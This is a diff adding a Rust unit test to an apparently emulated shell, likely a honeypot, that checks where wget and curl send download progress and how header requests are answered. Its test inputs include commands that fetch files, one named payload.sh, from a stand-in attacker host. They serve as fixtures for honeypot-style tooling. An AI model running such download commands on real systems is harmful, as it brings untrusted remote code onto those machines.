@@ -89,6 +89,21 @@ mod tests {
     }
 
     #[test]
+    fn progress_goes_to_stderr() {
+        let mut shell = Shell::new("root", "debian");
+        for line in [
+            "wget http://evil.example/a",
+            "curl -O http://evil.example/b",
+        ] {
+            let out = shell.execute(line);
+            assert_eq!(out.stdout, "", "{line}");
+            assert!(!out.stderr.is_empty(), "{line}");
+        }
+        let headers = shell.execute("curl -I http://evil.example/");
+        assert!(headers.stdout.starts_with("HTTP/1.1 200 OK"));
+    }
+
+    #[test]
     fn downloaded_file_matches_the_reported_size() {
         for (tool, cmd, name) in [
             ("wget", "wget http://evil.example/payload.sh", "payload.sh"),
